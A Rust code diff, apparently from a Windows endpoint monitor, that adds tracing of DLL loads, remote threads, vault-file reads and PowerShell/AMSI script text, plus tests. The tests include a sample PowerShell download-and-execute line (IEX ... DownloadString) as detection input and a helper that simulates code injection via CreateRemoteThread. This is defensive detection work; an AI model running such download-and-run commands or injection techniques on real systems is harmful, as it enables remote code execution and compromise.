-                let Some(upper) = st.names.get(&key).map(|n| n.upper.clone()) else { return };
+                let Some(upper) = self.names.borrow().get(&key).map(|n| n.upper.clone()) else { return };
                 let image = self.image(&st, pid);
                 st.files.entry(upper).or_default().add(pid, &image, time);
             }
@@ -1496,23 +1863,24 @@ unsafe fn schema_from(info: *const TRACE_EVENT_INFO) -> Schema {
     Schema { fields }
 }
 
-enum Value {
+enum Value<'a> {
     Num(u64),
     Text(String),
-    /// A short binary field (an IPv6 address)
-    Bytes(Vec<u8>),
+    /// A binary field (an IPv6 address, what an antimalware scan saw), in the event's own data:
+    /// as long as the event allows (64 KB at most, the size of the session's buffers)
+    Bytes(&'a [u8]),
     Other,
 }
 
 /// The decoded fields of one event, up to the first one that cannot be decoded.
 struct Fields<'a> {
     schema: &'a Schema,
-    values: Vec<Value>,
+    values: Vec<Value<'a>>,
 }
 
 impl<'a> Fields<'a> {
-    fn decode(schema: &'a Schema, data: &[u8], ptr: usize) -> Fields<'a> {
-        let mut values: Vec<Value> = Vec::with_capacity(schema.fields.len());
+    fn decode(schema: &'a Schema, data: &'a [u8], ptr: usize) -> Fields<'a> {
+        let mut values: Vec<Value<'a>> = Vec::with_capacity(schema.fields.len());
         let mut off = 0usize;
         for f in &schema.fields {
             let num_at = |i: u16| match values.get(i as usize) {
@@ -1565,8 +1933,8 @@ impl<'a> Fields<'a> {
 }
 
 /// Size and value of one field (TDH_INTYPE_*). None: unknown type or not enough data.
-fn read_value(in_type: u16, data: &[u8], ptr: usize, count: usize, length: usize) -> Option<(usize, Value)> {
-    let fixed = |n: usize| -> Option<(usize, Value)> {
+fn read_value<'a>(in_type: u16, data: &'a [u8], ptr: usize, count: usize, length: usize) -> Option<(usize, Value<'a>)> {
+    let fixed = |n: usize| -> Option<(usize, Value<'a>)> {
         let total = n.checked_mul(count)?;
         let b = data.get(..total)?;
         let v = if count == 1 && n <= 8 {
@@ -1616,8 +1984,7 @@ fn read_value(in_type: u16, data: &[u8], ptr: usize, count: usize, length: usize
         9 | 10 | 12 | 17 | 21 => fixed(8),
         14 => {
             let n = length.checked_mul(count)?;
-            let b = data.get(..n)?;
-            Some((n, if n <= 16 { Value::Bytes(b.to_vec()) } else { Value::Other }))
+            Some((n, Value::Bytes(data.get(..n)?)))
         }
         15 | 18 => fixed(16),
         16 | 29 => fixed(ptr),
@@ -1779,9 +2146,9 @@ mod tests {
     /// The fields the consumer reads exist in the schemas of this version of Windows.
     #[test]
     fn schemas_have_the_fields_we_read() {
-        let file = manifest(&FILE_PROVIDER, &[10, 11, 16, 26, 27, 30]);
+        let file = manifest(&FILE_PROVIDER, &[10, 11, 15, 16, 26, 27, 30]);
         let reg = manifest(&REGISTRY_PROVIDER, &[1, 2, 3, 5, 6, 15]);
-        let proc = manifest(&PROCESS_PROVIDER, &[1, 2]);
+        let proc = manifest(&PROCESS_PROVIDER, &[1, 2, 3, 5]);
         for (name, list) in [("file", &file), ("registry", &reg), ("process", &proc)] {
             for e in list.iter() {
                 println!("{} {} v{} keywords {:#x}: {:?}", name, e.0, e.1, e.3, e.2.iter().map(|f| format!("{}:{}", f.0, f.1)).collect::<Vec<_>>());
@@ -1789,6 +2156,7 @@ mod tests {
         }
         has(&file, 10, &["FileKey", "FileName"]);
         has(&file, 11, &["FileKey"]);
+        has(&file, 15, &["FileKey", "IOSize"]);
         has(&file, 16, &["FileKey"]);
         has(&file, 26, &["FilePath"]);
         has(&file, 27, &["FilePath"]);
@@ -1802,8 +2170,12 @@ mod tests {
         // The keywords the session enables cover every event the consumer reads
         for (list, ids, keywords) in [
             (&file, &[10u16, 11, 16, 26, 27, 30][..], FILE_KEYWORDS),
+            (&file, &[10, 11][..], FILE_NAME_KEYWORDS),
+            (&file, &[15][..], FILE_READ_KEYWORDS),
             (&reg, &[1, 2, 3, 5, 6, 15][..], REGISTRY_KEYWORDS),
             (&proc, &[1, 2][..], PROCESS_KEYWORDS),
+            (&proc, &[3][..], THREAD_KEYWORDS),
+            (&proc, &[5][..], IMAGE_KEYWORDS),
         ] {
             for id in ids {
                 let e = list.iter().filter(|e| e.0 == *id).max_by_key(|e| e.1).unwrap();
@@ -1812,11 +2184,47 @@ mod tests {
         }
         has(&proc, 1, &["ProcessID", "ParentProcessID", "ImageName"]);
         has(&proc, 2, &["ProcessID"]);
+        has(&proc, 3, &["ProcessID", "ThreadID", "StartAddr", "Win32StartAddr"]);
+        has(&proc, 5, &["ProcessID", "ImageName", "ImageBase", "ImageSize"]);
+        // The consumer reads the process a thread starts in before decoding: the first field
+        for e in proc.iter().filter(|e| e.0 == 3) {
+            assert_eq!(e.2.first().map(|f| (f.0.as_str(), f.1)), Some(("ProcessID", 8)), "thread start v{}", e.1);
+        }
+    }
+
+    /// The PowerShell and antimalware scan fields the consumer reads exist, and the keywords the
+    /// session asks for cover the events.
+    #[test]
+    fn script_schemas_have_the_fields_we_read() {
+        let ps = manifest(&POWERSHELL_PROVIDER, &POWERSHELL_EVENTS);
+        let amsi = manifest(&AMSI_PROVIDER, &AMSI_EVENTS);
+        for (name, list) in [("powershell", &ps), ("amsi", &amsi)] {
+            for e in list.iter() {
+                println!("{} {} v{} keywords {:#x}: {:?}", name, e.0, e.1, e.3, e.2.iter().map(|f| format!("{}:{}", f.0, f.1)).collect::<Vec<_>>());
+            }
+        }
+        has(&ps, 4104, &["MessageNumber", "MessageTotal", "ScriptBlockText", "ScriptBlockId", "Path"]);
+        has(&amsi, 1101, &["scanResult", "appname", "contentname", "contentsize", "originalsize", "content"]);
+        for e in ps.iter() {
+            assert!(e.3 & POWERSHELL_KEYWORDS & 0xFFFF_FFFF_FFFF != 0, "PowerShell event {} keywords {:#x}", e.0, e.3);
+        }
+        for e in amsi.iter() {
+            assert!(e.3 & AMSI_KEYWORDS & 0xFFFF_FFFF_FFFF != 0, "AMSI event {} keywords {:#x}", e.0, e.3);
+            // The content is binary, its length in contentsize
+            let content = e.2.iter().find(|f| f.0 == "content").unwrap();
+            assert_eq!(content.1, 14, "AMSI v{} content", e.1);
+        }
     }
 
     fn test_consumer() -> Consumer {
         Consumer {
-            shared: Arc::new(Shared { state: Mutex::new(State::default()), keep_all: true, events: AtomicU64::new(0), latest: AtomicU64::new(0) }),
+            shared: Arc::new(Shared {
+                state: Mutex::new(State::default()),
+                keep_all: true,
+                events: AtomicU64::new(0),
+                latest: AtomicU64::new(0),
+                notices_lost: AtomicU64::new(0),
+            }),
             devices: Vec::new(),
             user_sid: "S-1-5-21-1-2-3-1001".into(),
             schemas: RefCell::new(HashMap::new()),
@@ -1824,9 +2232,138 @@ mod tests {
             dump: None,
             own_pid: 0,
             net: Some(NetWatch::new(crate::netwatch::Source::Trace)),
-            net_images: RefCell::new(HashMap::new()),
+            images: RefCell::new(HashMap::new()),
             procs: None,
+            names: RefCell::new(HashMap::new()),
+            windows_dlls: HashSet::new(),
+            kernel_program: Arc::from(KERNEL_PROGRAM),
+            loads: None,
+            threads: None,
+            reads: None,
+            read_pids: RefCell::new((u64::MAX, HashMap::new())),
+            scripts: None,
+            parts: RefCell::new(Parts::default()),
+            notices: None,
         }
+    }
+
+    fn fields_schema(fields: &[(&str, u16)]) -> Schema {
+        Schema { fields: fields.iter().map(|(n, t)| Field { name: n.to_string(), in_type: *t, flags: 0, count: 1, length: 0 }).collect() }
+    }
+
+    fn utf16z(s: &str) -> Vec<u8> {
+        s.encode_utf16().chain([0]).flat_map(|u| u.to_le_bytes()).collect()
+    }
+
+    /// Loads, threads, reads and scripts go from the events to the stores, and what deserves a
+    /// look becomes a notice.
+    #[test]
+    fn trace_events_reach_the_live_monitor() {
+        let mut c = test_consumer();
+        let (tx, rx) = crossbeam_channel::unbounded();
+        c.own_pid = 7;
+        c.loads = Some(LoadLog::new());
+        c.threads = Some(RefCell::new(ThreadFilter::default()));
+        c.reads = Some(ReadLog::new());
+        c.scripts = Some(ScriptLog::new());
+        c.notices = Some(tx);
+        c.windows_dlls = ["version.dll"].iter().map(|s| Box::from(*s)).collect();
+        c.reads.as_ref().unwrap().set_programs(&crate::program_filter::ProgramFilter::parse("chosen.exe"));
+        {
+            let mut st = c.shared.lock();
+            for (pid, image) in [(42, r"C:\Tools\chosen.exe"), (43, r"C:\Tools\other.exe")] {
+                st.by_pid.insert(pid, Process { pid, parent: 1, image: Arc::from(image), started: 0, exited: None });
+            }
+        }
+        // A program started: its first thread, started by its parent, is left out
+        let start = fields_schema(&[("ProcessID", 8), ("ParentProcessID", 8), ("ImageName", 1)]);
+        let mut d = Vec::new();
+        d.extend(44u32.to_le_bytes());
+        d.extend(43u32.to_le_bytes());
+        d.extend(utf16z(r"C:\App\app.exe"));
+        c.on_process(1, &Fields::decode(&start, &d, 8), 1);
+        let thread = fields_schema(&[("ProcessID", 8), ("ThreadID", 8), ("StartAddr", 16), ("Win32StartAddr", 16)]);
+        let th = |target: u32, tid: u32, addr: u64| {
+            let mut d = Vec::new();
+            d.extend(target.to_le_bytes());
+            d.extend(tid.to_le_bytes());
+            d.extend(0x7ff0_0000_0000u64.to_le_bytes());
+            d.extend(addr.to_le_bytes());
+            d
+        };
+        let d = th(44, 1, 0x1000);
+        c.on_thread(&Fields::decode(&thread, &d, 8), 43, 2);
+        // A DLL with the name of a Windows DLL, and a driver
+        let image = fields_schema(&[("ImageBase", 16), ("ImageSize", 16), ("ProcessID", 8), ("ImageName", 1)]);
+        let load = |base: u64, pid: u32, name: &str| {
+            let mut d = Vec::new();
+            d.extend(base.to_le_bytes());
+            d.extend(0x10000u64.to_le_bytes());
+            d.extend(pid.to_le_bytes());
+            d.extend(utf16z(name));
+            d
+        };
+        let d = load(0x5000_0000, 44, r"\??\C:\App\VERSION.dll");
+        c.on_image(&Fields::decode(&image, &d, 8), 3);
+        let d = load(0xFFFF_F800_0000_0000, 0, r"\SystemRoot\System32\drivers\probe.sys");
+        c.on_image(&Fields::decode(&image, &d, 8), 4);
+        // Then another program starts a thread in it, at an address inside that DLL; DeltaScope's
+        // own threads are left out
+        let d = th(44, 2, 0x5000_1234);
+        c.on_thread(&Fields::decode(&thread, &d, 8), 42, 5);
+        c.on_thread(&Fields::decode(&thread, &d, 8), 7, 5);
+        // A sensitive file and a plain one, each read by a chosen and another program
+        let name = fields_schema(&[("FileKey", 16), ("FileName", 1)]);
+        for (key, path) in [(1u64, r"\??\C:\Users\Bob\Vault\db.kdbx"), (2, r"\??\C:\Data\plain.txt")] {
+            let mut d = Vec::new();
+            d.extend(key.to_le_bytes());
+            d.extend(utf16z(path));
+            c.on_file(10, &Fields::decode(&name, &d, 8), 42, 6);
+        }
+        let read = fields_schema(&[("FileKey", 16), ("IOSize", 8)]);
+        for (key, pid) in [(1u64, 43u32), (1, 43), (2, 43), (2, 42), (2, 42)] {
+            let mut d = Vec::new();
+            d.extend(key.to_le_bytes());
+            d.extend(512u32.to_le_bytes());
+            c.on_file(15, &Fields::decode(&read, &d, 8), pid, 7);
+        }
+        // A script block in two parts, that downloads code and runs it
+        let ps = fields_schema(&[("MessageNumber", 7), ("MessageTotal", 7), ("ScriptBlockText", 1), ("ScriptBlockId", 1), ("Path", 1)]);
+        for (n, part) in [(2u32, "DownloadString('http://x/a')"), (1, "IEX (New-Object Net.WebClient).")] {
+            let mut d = Vec::new();
+            d.extend(n.to_le_bytes());
+            d.extend(2u32.to_le_bytes());
+            d.extend(utf16z(part));
+            d.extend(utf16z("{block}"));
+            d.extend(utf16z(""));
+            c.on_powershell(&Fields::decode(&ps, &d, 8), 43, 8);
+        }
+
+        let notices: Vec<String> = rx
+            .try_iter()
+            .map(|n| match n {
+                Notice::Driver { path, .. } => format!("driver {}", path),
+                Notice::Dll { pid, path, reason, .. } => format!("dll {} {} {}", pid, path, reason == crate::loads::SIDE_LOADING_REASON),
+                Notice::Thread { creator, target, start, .. } => format!("thread {} {} {:#x}", creator, target, start),
+                Notice::Read { pid, path, .. } => format!("read {} {}", pid, path),
+                Notice::Script(s) => format!("script {} {}", s.pid, s.text.as_deref().unwrap_or("")),
+            })
+            .collect();
+        assert_eq!(
+            notices,
+            vec![
+                r"dll 44 C:\App\VERSION.dll true".to_string(),
+                format!(r"driver {}\System32\drivers\probe.sys", win::windows_dir()),
+                "thread 42 44 0x50001234".to_string(),
+                r"read 43 C:\Users\Bob\Vault\db.kdbx".to_string(),
+                "script 43 IEX (New-Object Net.WebClient).DownloadString('http://x/a')".to_string(),
+            ]
+        );
+        assert_eq!(c.loads.as_ref().unwrap().module_at(44, 0x5000_1234).as_deref(), Some(r"C:\App\VERSION.dll"));
+        // The chosen program's reads of the plain file, the other program's of the vault only
+        let reads = c.reads.as_ref().unwrap().list();
+        let got: Vec<(&str, &str, u64, u64)> = reads.iter().map(|r| (file_name(&r.program), file_name(&r.path), r.count, r.bytes)).collect();
+        assert_eq!(got, vec![("other.exe", "db.kdbx", 2, 1024), ("chosen.exe", "plain.txt", 2, 1024)]);
     }
 
     /// The network fields are decoded as the kernel writes them: addresses and ports in network
@@ -2027,6 +2564,10 @@ mod tests {
         assert_eq!(dos_path(r"\Device\HarddiskVolume33\a", &devices), r"\Device\HarddiskVolume33\a");
         assert_eq!(dos_path(r"\??\C:\x", &devices), r"C:\x");
         assert_eq!(dos_path(r"\Device\Mup\server\share\f", &devices), r"\\server\share\f");
+        // Drivers loaded early
+        let win = win::windows_dir();
+        assert_eq!(dos_path(r"\SystemRoot\System32\drivers\x.sys", &devices), format!(r"{}\System32\drivers\x.sys", win));
+        assert_eq!(dos_path(r"\Windows\System32\drivers\y.sys", &devices), format!(r"{}\Windows\System32\drivers\y.sys", &win[..2]));
         let sid = "S-1-5-21-1-2-3-1001";
         assert_eq!(reg_path(r"\REGISTRY\MACHINE\SOFTWARE\X", sid).as_deref(), Some(r"HKLM\SOFTWARE\X"));
         assert_eq!(reg_path(r"\Registry\Machine", sid).as_deref(), Some("HKLM"));
@@ -2071,6 +2612,7 @@ mod tests {
         assert_eq!(f.text("FileName").as_deref(), Some("C:\\x"));
         assert_eq!(f.num("Size"), Some(3));
         assert_eq!(f.text("Tail").as_deref(), Some("ok"));
+        assert_eq!(f.bytes("Data"), Some(&[9u8, 9, 9][..]));
         // 32-bit pointers
         let f = Fields::decode(&schema, &d[4..], 4);
         assert_eq!(f.num("FileKey"), Some(0x1122_3344));
@@ -2105,13 +2647,167 @@ mod tests {
         assert_eq!(short_names(&describe(&[other, app])), "other.exe +1");
     }
 
+    /// The tests that start a trace take turns: a process has one session name.
+    static ONE_TRACE: Mutex<()> = Mutex::new(());
+
+    /// Run by `live_tracing` in a process of its own (DELTASCOPE_INJECT=<process ID>): starts a
+    /// thread in that process, as code injection does (the thread only sleeps 10 ms).
+    #[test]
+    #[ignore = "run by live_tracing"]
+    fn inject_helper() {
+        use windows_sys::Win32::System::LibraryLoader::{GetModuleHandleW, GetProcAddress};
+        use windows_sys::Win32::System::Threading::{CreateRemoteThread, WaitForSingleObject, LPTHREAD_START_ROUTINE, PROCESS_ALL_ACCESS};
+        let Some(pid) = std::env::var("DELTASCOPE_INJECT").ok().and_then(|p| p.parse::<u32>().ok()) else { return };
+        unsafe {
+            let sleep = GetProcAddress(GetModuleHandleW(wide("kernel32.dll").as_ptr()), c"Sleep".as_ptr() as *const u8);
+            // kernel32.dll is at the same address in every process
+            let start: LPTHREAD_START_ROUTINE = std::mem::transmute(sleep);
+            let h = OpenProcess(PROCESS_ALL_ACCESS, 0, pid);
+            assert!(!h.is_null(), "open the process");
+            let mut tid = 0u32;
+            let t = CreateRemoteThread(h, null(), 0, start, 10usize as *const c_void, 0, &mut tid);
+            assert!(!t.is_null(), "CreateRemoteThread");
+            WaitForSingleObject(t, 5000);
+            CloseHandle(t);
+            CloseHandle(h);
+        }
+    }
+
+    /// As administrator: the DLLs a program loads, a thread another program starts in it, the
+    /// files a chosen program reads and a sensitive file read by a program it does not belong
+    /// to, and the text of a PowerShell command, all come from the trace (counts and timings are
+    /// printed).
+    #[test]
+    fn live_tracing() {
+        if !win::is_admin() {
+            return;
+        }
+        let _one = ONE_TRACE.lock().unwrap_or_else(|e| e.into_inner());
+        let (loads, reads, scripts) = (LoadLog::new(), ReadLog::new(), ScriptLog::new());
+        reads.set_programs(&crate::program_filter::ProgramFilter::parse("cmd.exe"));
+        let (tx, rx) = crossbeam_channel::unbounded();
+        let t0 = Instant::now();
+        let t = Tracer::start(TraceOptions {
+            changes: true,
+            procs: Some(crate::proclog::ProcLog::new(crate::proclog::Source::Trace)),
+            loads: Some(loads.clone()),
+            threads: true,
+            reads: Some(reads.clone()),
+            scripts: Some(scripts.clone()),
+            notices: Some(tx),
+            ..Default::default()
+        })
+        .expect("trace");
+        let started = t0.elapsed();
+        std::thread::sleep(Duration::from_millis(1500));
+        let notices = RefCell::new(Vec::<Notice>::new());
+        // Waits up to 20 s (the trace delivers its events a second or more late)
+        let wait = |what: &str, done: &dyn Fn(&[Notice]) -> bool| -> Duration {
+            let t = Instant::now();
+            loop {
+                notices.borrow_mut().extend(rx.try_iter());
+                if done(&notices.borrow()) {
+                    return t.elapsed();
+                }
+                assert!(t.elapsed() < Duration::from_secs(20), "{}: not seen in 20 s", what);
+                std::thread::sleep(Duration::from_millis(100));
+            }
+        };
+        let me = std::process::id();
+
+        // A program and the DLLs it loads
+        let mut child = std::process::Command::new("ping.exe").args(["-n", "60", "127.0.0.1"]).stdout(std::process::Stdio::null()).spawn().expect("ping");
+        let pid = child.id();
+        let loads_took = wait("the DLLs of the program", &|_| loads.list().iter().filter(|l| l.pid == pid).count() >= 3);
+        // Another program starts a thread in it
+        let helper = std::process::Command::new(std::env::current_exe().unwrap())
+            .args(["etw::tests::inject_helper", "--exact", "--ignored", "--test-threads=1"])
+            .env("DELTASCOPE_INJECT", pid.to_string())
+            .output()
+            .expect("helper");
+        assert!(helper.status.success(), "helper: {}", String::from_utf8_lossy(&helper.stdout));
+        let is_thread = |n: &Notice| matches!(n, Notice::Thread { target, .. } if *target == pid);
+        let thread_took = wait("the thread started in the program", &|n| n.iter().any(is_thread));
+        let thread = notices.borrow().iter().find(|n| is_thread(n)).cloned().unwrap();
+        let Notice::Thread { creator, start, .. } = &thread else { unreachable!() };
+        assert!(*creator != me && *creator != pid, "the helper started it");
+        let module = loads.module_at(pid, *start).map(|m| m.to_lowercase());
+        assert!(module.as_deref().is_some_and(|m| m.ends_with("kernel32.dll") || m.ends_with("kernelbase.dll")), "the thread starts in kernel32");
+        let ev = crate::monitor::trace::event(thread, Some(&loads));
+        assert!(ev.change.category == "threads" && ev.change.sensitive && ev.change.program().is_some());
+
+        // The files a chosen program reads, and a sensitive one
+        let dir = std::env::temp_dir().join(format!("DeltaScope-reads-{}", me));
+        std::fs::create_dir_all(&dir).unwrap();
+        let (plain, vault) = (dir.join("plain.txt"), dir.join("test.kdbx"));
+        std::fs::write(&plain, vec![b'x'; 50_000]).unwrap();
+        std::fs::write(&vault, vec![b'y'; 10_000]).unwrap();
+        // As typed: cmd.exe does not read quotes escaped the C way
+        let cmd = format!("/s /c \"type \"{}\" >nul & type \"{}\" >nul\"", plain.display(), vault.display());
+        let status = std::os::windows::process::CommandExt::raw_arg(&mut std::process::Command::new("cmd.exe"), cmd).status().expect("cmd");
+        assert!(status.success());
+        let read_by_cmd = |name: &str| {
+            reads.list().iter().any(|r| file_name(&r.program).eq_ignore_ascii_case("cmd.exe") && file_name(&r.path).eq_ignore_ascii_case(name) && r.bytes > 0)
+        };
+        let reads_took = wait("the files cmd.exe read", &|n| {
+            read_by_cmd("plain.txt") && n.iter().any(|n| matches!(n, Notice::Read { path, .. } if file_name(path).eq_ignore_ascii_case("test.kdbx")))
+        });
+        let plain_read = reads.list().into_iter().find(|r| file_name(&r.path).eq_ignore_ascii_case("plain.txt")).unwrap();
+        assert!(plain_read.bytes >= 50_000 && plain_read.kind.is_none() && !plain_read.flagged, "{:?}", plain_read);
+
+        // A PowerShell command: through the antimalware scan, and the script block events when
+        // PowerShell's script block logging is on
+        let marker = format!("Probe{}", me);
+        let ps = std::process::Command::new("powershell.exe")
+            .args(["-NoProfile", "-NonInteractive", "-Command", &format!("Write-Output ('DeltaScope' + '{}')", marker)])
+            .output()
+            .expect("powershell");
+        assert!(String::from_utf8_lossy(&ps.stdout).contains(&marker));
+        let (block_events, amsi) = t.script_sources();
+        assert!(block_events && amsi, "PowerShell's and the antimalware scan's events");
+        let logging = crate::scripts::script_block_logging();
+        let script_took = wait("the PowerShell command", &|_| {
+            scripts.list().iter().any(|s| {
+                s.text.as_deref().is_some_and(|t| t.contains(&marker))
+                    && s.sources.contains(&crate::scripts::AMSI)
+                    && (!logging || s.sources.contains(&crate::scripts::SCRIPT_BLOCK))
+            })
+        });
+
+        let _ = child.kill();
+        let _ = child.wait();
+        let _ = std::fs::remove_dir_all(&dir);
+        let (lost, buffers) = t.lost();
+        let n = notices.borrow().len();
+        println!(
+            "live tracing: started in {} ms; seen after {} ms (DLLs), {} ms (thread), {} ms (reads), {} ms (script); {} events in {:.1} s, {} lost, {} buffers lost; {} loads, {} pairs of program and file read, {} scripts, {} notices ({} lost); PowerShell script block logging {}",
+            started.as_millis(),
+            loads_took.as_millis(),
+            thread_took.as_millis(),
+            reads_took.as_millis(),
+            script_took.as_millis(),
+            t.event_count(),
+            t0.elapsed().as_secs_f64(),
+            lost,
+            buffers,
+            loads.len(),
+            reads.len(),
+            scripts.len(),
+            n,
+            t.notices_lost(),
+            if logging { "on" } else { "off: only the antimalware scan's copy is checked" }
+        );
+        t.stop();
+    }
+
     /// Without administrator rights the trace refuses to start, with a clear reason.
     #[test]
     fn needs_administrator() {
         assert!(current_control_set().starts_with("ControlSet00"));
+        let _one = ONE_TRACE.lock().unwrap_or_else(|e| e.into_inner());
         if win::is_admin() {
             let log = crate::proclog::ProcLog::new(crate::proclog::Source::Trace);
-            let t = Tracer::start(false, true, false, Some(log.clone())).expect("trace");
+            let t = Tracer::start(TraceOptions { changes: true, procs: Some(log.clone()), ..Default::default() }).expect("trace");
             std::thread::sleep(Duration::from_millis(1500));
             // A process that ends at once: its command line comes from the kernel session
             let mut child = std::process::Command::new("cmd.exe").args(["/c", "exit 3"]).spawn().expect("cmd");
@@ -2141,7 +2837,7 @@ mod tests {
             assert_eq!(me.exit_code, Some(3));
             t.stop();
         } else {
-            let e = Tracer::start(false, true, false, None).err().expect("refused");
+            let e = Tracer::start(TraceOptions { changes: true, ..Default::default() }).err().expect("refused");
             assert!(e.contains("administrators"));
         }
     }
